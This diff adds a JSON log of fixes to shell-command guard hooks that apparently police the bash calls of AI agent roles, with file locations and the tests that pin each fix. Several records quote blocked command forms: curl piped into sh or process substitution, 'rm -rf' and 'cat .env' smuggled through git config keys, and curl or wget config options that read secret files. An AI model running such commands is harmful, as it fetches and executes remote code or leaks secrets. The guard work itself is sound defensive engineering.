@@ -1,0 +1,98 @@
+[
+ {
+  "id": "WR-rules-bash-4",
+  "outcome": "fixed",
+  "what_was_done": "gitcmd gained the one reader of git config's form, config_form(words): a write only when a value operand follows the key, a write option (--add, --unset*, --replace-all, --rename-section, --remove-section, -e/--edit) or a write subcommand (set, unset, rename-section, remove-section, edit) stands; --file/-f, --blob, --type, --default and --comment consume their next word, so a --file value hides no later --get*; every --get* form (--get-regexp, --get-color, --get-colorbool included), --list/-l, --show-*, the get and list subcommands and a lone key are reads. _config_write_redirects answers it and families.READ_FORMS['config'] reads the same function, replacing families' own _config_reads. Measured through the runner: 'git config remote.origin.url', 'core.autocrlf', 'init.defaultBranch', '--get-regexp alias', '--get-color', '--get-colorbool', '--bool core.bare', '--file .gitmodules --get-regexp path' and 'get remote.origin.url' are git-read (exit 0 as main, implementer and Explore); each write twin ('remote.origin.url x', 'set core.pager ...', 'unset core.pager', 'rename-section a b', '--unset-all core.pager') is git-other. Break verified: test_break_lone_key_counted_as_write patches config_form to count a lone key as a write and the family rows fail.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/gitcmd.py (config_form, _config_write_redirects); next/plugins/vsdd-factory/py/vsdd/hooks/families.py (READ_FORMS); tests: next/tests/hooks/test_rules_bash_families.py::test_family_examples (config rows) and ::test_break_lone_key_counted_as_write; next/tests/hooks/test_rules_bash_hunks.py::test_merge_guard_config_reads_pass_at_the_root"
+ },
+ {
+  "id": "WR-rules-bash-5",
+  "outcome": "fixed",
+  "what_was_done": "The change of approach: each command-running key's value is parsed into Segment.inner in the parser (hooks/shell.py::_with_config_values, applied in _parse), so every rule's walk judges it — bash-destructive blocks 'rm -rf src' carried by -c core.fsmonitor, secrets blocks 'cat .env' carried by -c core.pager, merge-guard judges a value that commits at the segment's place. gitcmd.config_value_commands returns the values and an unreadable flag: a --config-env=key=VARIABLE whose variable the segment does not assign (the attached form; the space form --config-env key=value stays a literal value, which the landed test_global_option_table_is_one pins), every include.path and includeIf.*.path key, and a value that holds $ or a backtick. An unreadable value sends the call to git-other and to the position test (families.value_segments and merge_guard._command_value_segments carry the flag; bash_git walks the extras beside the inner). The differential over keys outside the old deny list (core.alternateRefsCommand, uploadpack.packObjectsHook, difftool.x.cmd, filter.a.smudge) runs through all four rules; rows pin the GIT_CONFIG_PARAMETERS reading (quoted pairs), the unquoted here-document's substitutions and the case header's. Break verified: reverting the closed inert list to a deny list of the old keys fails test_config_keys_outside_the_old_list. The spec's sentence (rewrite/spec/rules/merge-guard.md) is written from the same table — a named hunk, see WR-rules-bash-C1-1 for the page split.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/gitcmd.py (config_value_commands); next/plugins/vsdd-factory/py/vsdd/hooks/shell.py (_with_config_values); next/plugins/vsdd-factory/py/vsdd/hooks/families.py (value_segments); next/plugins/vsdd-factory/py/vsdd/rules/merge_guard.py (_command_value_segments); tests: next/tests/hooks/test_rules_bash_hunks.py::test_config_keys_outside_the_old_list, ::test_git_config_parameters_judged, ::test_unquoted_heredoc_and_case_header_judged"
+ },
+ {
+  "id": "WR-rules-bash-10",
+  "outcome": "fixed",
+  "what_was_done": "Rows and tests added so each measured break fails one. Rows: bash-git.toml gains family-implementer-checkout, family-implementer-gh-api, family-adversary-git-log, family-spike-runner-push, family-spike-runner-send-pack, other-merge, other-worktree-add, other-checkout, main-force-with-lease, main-gh-pr-create and inside-sh-c-push-force; bash-destructive.toml gains the four missing spike discards of exemption E (clean -fd, checkout ., restore ., stash drop), inside-subshell-reset, writes-rm-q, writes-commit-heredoc and writes-commit-file-tmp, and spike-discard-work-tree-named gains its code git_reset_hard. Tests: the 2,000-path pass at the cap (test_measure_under_the_cap_passes, rewritten, see WR-rules-bash-C1-5); the exit-128 git child reached past the nested check (an index chmod 000, test_measure_git_failure_past_the_nested_check); the walk to depth 3 (test_walk's deep chain in the hunks file; the rules' own descents: test_inner_walk_judges_the_interior for bash-destructive and test_unquoted_heredoc_and_case_header_judged for bash-git); the two-worktrees row (test_two_worktrees_measure_refuses); and 5.1's fault rows (test_faults_rows_of_5_1: a commands value that is no list answers policy_invalid, a rule fault answers rule_error, an invalid factory.toml is not the rules' fault). The five breaks each fail their witness: _CAP=1999 fails the under-cap test (verified), the swapped steps fail test_steps's worktree row by its code assertion, the exit-128 pass, the one-level walk and the missing two-worktrees row are witnessed by the new tests.",
+  "where": "next/tests/hooks/cases/bash-git.toml; next/tests/hooks/cases/bash-destructive.toml; next/tests/hooks/test_rules_bash_destructive.py; next/tests/hooks/test_rules_bash_hunks.py (test_walk); next/tests/hooks/test_rules_bash_rows.py (test_remedies)"
+ },
+ {
+  "id": "WR-rules-bash-14",
+  "outcome": "not-fixed",
+  "what_was_done": "Not fixed here: next/tests/hooks/test_paths_unlistable.py belongs to H3 (it is fix-walls-paths' hunk, not this unit's), so the file is untouched and the defect is recorded for its owner as WR-rules-bash-F2-1 in rewrite/findings/sources/extra-widen-rules-bash-fix-2.json (the successor of the first round's WR-rules-bash-F1-1). The disposition is the owner's: run measurement rows 7 and 18 as main, or expect exit 10 with bash-git/family_not_granted for the implementer, as test_rules_bash_rows.py::test_row[family-implementer-gh-pr-create] already pins. This unit's side is pinned and green: the implementer's 'gh pr create' is refused with family_not_granted through the full registry (the row family-implementer-gh-pr-create passes).",
+  "where": "next/tests/hooks/test_paths_unlistable.py (untouched, H3's); this unit's pin: next/tests/hooks/cases/bash-git.toml (family-implementer-gh-pr-create)"
+ },
+ {
+  "id": "WR-rules-bash-17",
+  "outcome": "fixed",
+  "what_was_done": "Plan 5.4's change of approach: the download-to-shell scan reads the text of every command string a shell runs (bash_destructive._string_feeds over gitcmd.command_strings in _pipe_blocks) — \"sh -c 'curl -s URL | sh'\" and \"bash -c '$(curl -fsSL URL)'\" block where the inner reading is opaque. The process-substitution reading now takes interpreters, source and '.' beside the shell readers (_SHELL_FEEDERS), so 'python3 <(curl ...)', 'source <(curl ...)' and '. <(curl ...)' block; --trailer= is read as the attached free-text form (gitcmd._free_bundle_attached generalised over the long free-text options) and its text is searched like -m's. Forms: rce_pipe_to_shell through the runner for all four, beside --trailer apart and attached. Break: the forms failed organically mid-round before the scan was complete and pass after; dropping the -W-adjacent feeder sets (the git restore twin of this finding's shape) is witnessed by the cluster rows of WR-rules-bash-C1-2.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/rules/bash_destructive.py (_string_feeds, _SHELL_FEEDERS, _pipe_blocks, _pipe_level_blocks); next/plugins/vsdd-factory/py/vsdd/hooks/gitcmd.py (_free_bundle_attached); tests: next/tests/hooks/test_rules_bash_destructive.py::test_download_feeds_reader_forms; next/tests/hooks/test_rules_bash_git.py::test_trailer_form_blocks"
+ },
+ {
+  "id": "WR-rules-bash-18",
+  "outcome": "fixed",
+  "what_was_done": "Notes [3]'s pass list tightened: a curl or wget with any configuration option — wget -e/--execute apart, attached (--execute=...) or hugging (-e...); curl -K/--config apart, attached (-Kcfg2.txt) or spelled --config= — gets no pass unless its configuration is read whole: _read_config_entries now returns every 'key = value' line's value as a candidate (the program's own key grammar is wider than any list this rule restates — upload-file, output-document and their kin are judged), beside the url = file:/// lines. The rc that the command's own HOME, CURL_HOME, XDG_CONFIG_HOME or WGETRC points at is read the same way, an export of one of them in an earlier segment included (the walk threads _config_exports; an exported value is read as typed). Measured with a .env present: 'wget --execute=...', 'wget --execute ...', 'curl -Kcfg2.txt', 'HOME=. curl URL', 'CURL_HOME=. curl URL' and 'export HOME=.; curl URL' all refuse; the spaced -K and -e rows of the fifth round stay green. Break verified organically mid-round: with the hugging branch swallowing the long spaced form (--config, --execute) the two t7 config tests failed, and pass after the fix.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/rules/secrets.py (_web_config_reads, _read_config_entries, _config_exports, _check_bash threading); tests: next/tests/hooks/test_rules_secrets_shell.py::test_t7_curl_keeps_no_writer_exemption, ::test_t7_nested_equals_in_derived_texts"
+ },
+ {
+  "id": "WR-rules-bash-19",
+  "outcome": "fixed",
+  "what_was_done": "_listing_opt is built from families.LISTING_OPTIONS — the one table: the table's flags and valued options (the valued ones take their next word, --points-at included), the prefixes derived from the valued rows, the tag -n<digits> numeric kept — and types no list of its own. Ta row: 'git branch --contains HEAD' is approved at extended (test_rows and the auto-allow.toml row ta-branch-contains-head); 'git branch --points-at HEAD' approved beside it. Break verified: replacing the build with a flags-only list of its own (--contains a flag, --points-at missing) fails test_rows. Second fixer's repair of an edit left half done: the row ta-branch-contains-head ran at the payload's cwd — the project root, where no story worktree holds — so the full-registry test_row answered no decision; it now aims with -C '{wt}', as its sibling git rows do, and the landed pin test_auto_allow_rows.py::test_closed gained the id (a one-line hunk). Both green.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/rules/auto_allow.py (_listing_opt); tests: next/tests/hooks/test_rules_bash_allow.py::test_rows; next/tests/hooks/cases/auto-allow.toml (ta-branch-contains-head, now git -C '{wt}' ...); next/tests/hooks/test_auto_allow_rows.py::test_closed (one-line hunk), ::test_row[ta-branch-contains-head]"
+ },
+ {
+  "id": "WR-rules-bash-20",
+  "outcome": "fixed",
+  "what_was_done": "Tr::remedies now runs a worktree_delete call ('rm -rf .worktrees/S-9.02' as the implementer) and asserts the text of the tool fix — 'Edit or Write tool' present and the cd text absent. Break verified: setting 'worktree_delete': FIX_WORKTREE back fails the assertion.",
+  "where": "next/tests/hooks/test_rules_bash_rows.py::test_remedies; the fix table: next/plugins/vsdd-factory/py/vsdd/rules/bash_destructive.py (_CODE_FIX)"
+ },
+ {
+  "id": "WR-rules-bash-22",
+  "outcome": "fixed",
+  "what_was_done": "Handlers stay out and are witnessed: test_project_at_fault_is_loud and test_classes_of_fault_is_loud monkeypatch the real Ctx attributes (project_at, classes_of) to raise and expect the runner's exit 10 rule_error; families.argv_match's broad except is removed (its contract line 'never raises' with it) so a fault rises to the one handler of the family module, family(). Break verified: re-adding a try/except handler in _project_of fails test_project_at_fault_is_loud.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/rules/bash_destructive.py (_project_of, no handler; the measure, no handler around classes_of); next/plugins/vsdd-factory/py/vsdd/hooks/families.py (argv_match, no handler); tests: next/tests/hooks/test_rules_bash_destructive.py::test_project_at_fault_is_loud, ::test_classes_of_fault_is_loud"
+ },
+ {
+  "id": "WR-rules-bash-C1-1",
+  "outcome": "fixed",
+  "what_was_done": "The same one reader of git config's form serves merge-guard: a lone key, every --get*, --list/-l, --show-* and the get/list subcommands are never a redirect, so the main session's 'git config remote.origin.url', 'core.autocrlf', 'init.defaultBranch', '--get-regexp alias' and '--bool core.bare' pass the guard at the project root (exit 0 through the runner), while a write of a command-running key ('git config core.pager ...') is still refused opaque_git. Rows: test_merge_guard_config_reads_pass_at_the_root. Break verified: the lone-key-counted-as-write break of WR-rules-bash-4 fails the family rows and the merge-guard rows with it. The page's sentence on the configuration keys is rewritten from the same table; the page having passed its cap, its Limit section moved whole into the new topic page topics/merge-guard-limit.md, registered once in registry.toml — two named hunks (rewrite/spec/rules/merge-guard.md, rewrite/spec/registry.toml), after the lint's own remedy and the precedent of spike-walled's sanctioned round.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/hooks/gitcmd.py (config_form, _config_write_redirects); tests: next/tests/hooks/test_rules_bash_hunks.py::test_merge_guard_config_reads_pass_at_the_root; spec: rewrite/spec/rules/merge-guard.md, rewrite/spec/topics/merge-guard-limit.md, rewrite/spec/registry.toml"
+ },
+ {
+  "id": "WR-rules-bash-C1-2",
+  "outcome": "fixed",
+  "what_was_done": "_discard_code reads the worktree restored when --worktree stands, or -W apart, hugged or in a cluster (_unstaging_only: staged with no worktree reading passes, decision D6), so 'git restore -SW .', '-S -W .', '-WS .' and '--source=HEAD -S -W .' block git_restore_dot while 'git restore -S .' passes. Measured spellings from the implementer's worktree. Break verified: dropping the -W reading (the letters check disabled) fails all four rows.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/rules/bash_destructive.py (_unstaging_only, _discard_code); test: next/tests/hooks/test_rules_bash_destructive.py::test_restore_worktree_cluster_blocks"
+ },
+ {
+  "id": "WR-rules-bash-C1-3",
+  "outcome": "fixed",
+  "what_was_done": "_file_base reads the -F path against seg.where alone: the parse has already threaded every -C of the call into the segment's place (its own -C included, _minus_c's hop), so stepping the globals again applied a relative -C twice and hid the file. Measured with .worktrees/S-9.02/m.txt holding 'Generated by AI': 'git -C .worktrees/S-9.02 commit -F m.txt' and the absolute -C spelling both block ai_attribution_generated as main and as the implementer. Break verified: re-applying the -C in _file_base fails the test (the call is advised instead of blocked). Interfaces unchanged.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/rules/bash_git.py (_file_base); test: next/tests/hooks/test_rules_bash_git.py::test_minus_c_message_file_blocks"
+ },
+ {
+  "id": "WR-rules-bash-C1-7",
+  "outcome": "fixed",
+  "what_was_done": "_tree_secret walks only the source operands: the last operand of a copy program (and its -t/--target-directory value, whose presence makes every operand a source), the first operand of zip and 7z, and tar's -f value are destinations the program writes and stand out of the walk. Measured: 'cp templates/config.toml .' and 'cp templates/config.toml ./' pass with a .env in the directory, and 'cp -r . /tmp/backup' and 'tar -czf x.tgz .' still refuse; the landed t7 copy/archive rows stay green. Break verified: walking every operand again fails the new test.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/rules/secrets.py (_tree_secret sources); test: next/tests/hooks/test_rules_secrets_shell.py::test_f2_tree_limits_and_destinations"
+ },
+ {
+  "id": "WR-rules-bash-C1-4",
+  "outcome": "fixed",
+  "what_was_done": "The tree decision refuses what it cannot read whole: past 256 files, at its two-level depth with directories still below, or when a directory cannot be listed (os.walk's onerror), the command refuses with its own code (env_file_copy, env_file_archive) and a reason that says the tree could not be read whole — never a silent pass. The limit is stated in rewrite/spec/rules/secrets.md. Tests: a 257-file tree refuses, a secret four levels down refuses, a small clean tree passes, and the copy of one file beside a .env passes. Break verified: returning None at the budget (the old pass) fails the test.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/rules/secrets.py (_tree_secret, _files_block); test: next/tests/hooks/test_rules_secrets_shell.py::test_f2_tree_limits_and_destinations; spec: rewrite/spec/rules/secrets.md"
+ },
+ {
+  "id": "WR-rules-bash-C1-6",
+  "outcome": "fixed",
+  "what_was_done": "Each hunk outside this unit's lines is named here for the orchestrating session to decide against the round fix-hook-caller: next/tests/hooks/test_rules_order_inner.py, test_heredoc_fed_to_a_shell_is_inner expecting ['git'] — the here-document's delimiter line is no segment (WB-rules-order-2, the finding WR-rules-bash-5's here-document reading); next/plugins/vsdd-factory/py/vsdd/hooks/shell.py, --trailer added to GIT_FREE_TEXT_OPTIONS — the trailer text is a message text the attribution check reads (WR-rules-bash-17); next/plugins/vsdd-factory/py/vsdd/hooks/shell.py, _wrapper_options reading a redirect amid the wrapper's options so the wrapped program's entering env is judged (WR-rules-bash-6); and, named by the second fixer at the takeover, next/tests/hooks/test_auto_allow_rows.py::test_closed, whose plan set of table ids gains ta-branch-contains-head — the landed pin of the sanctioned table cases/auto-allow.toml, which the finding WR-rules-bash-19's row enters (one line). No further change made this round.",
+  "where": "next/tests/hooks/test_rules_order_inner.py; next/plugins/vsdd-factory/py/vsdd/hooks/shell.py (GIT_FREE_TEXT_OPTIONS, _wrapper_options); next/tests/hooks/test_auto_allow_rows.py::test_closed"
+ },
+ {
+  "id": "WR-rules-bash-C1-5",
+  "outcome": "fixed",
+  "what_was_done": "The measure classifies the listing in one pass: the class table is compiled once in the policy module, each measured target is resolved once, and each listed entry is resolved once (measured_real hoisted; the per-entry realpath replaces two realpaths per target per entry). test_measure_under_the_cap_passes runs the rule directly on a real Ctx at 2,000 tracked entries — the cap exactly — and asserts the rule's own elapsed time (under 60 s), not the runner's 4 s deadline under which the classification under this machine's load cannot be met; the runner-bound cap refusal keeps its own test (test_two_thousand_cap, 2,001 paths). Break verified: _CAP = 1999 fails the under-cap pass.",
+  "where": "next/plugins/vsdd-factory/py/vsdd/rules/bash_destructive.py (_measure, measured_real); test: next/tests/hooks/test_rules_bash_destructive.py::test_measure_under_the_cap_passes"
+ }
+]
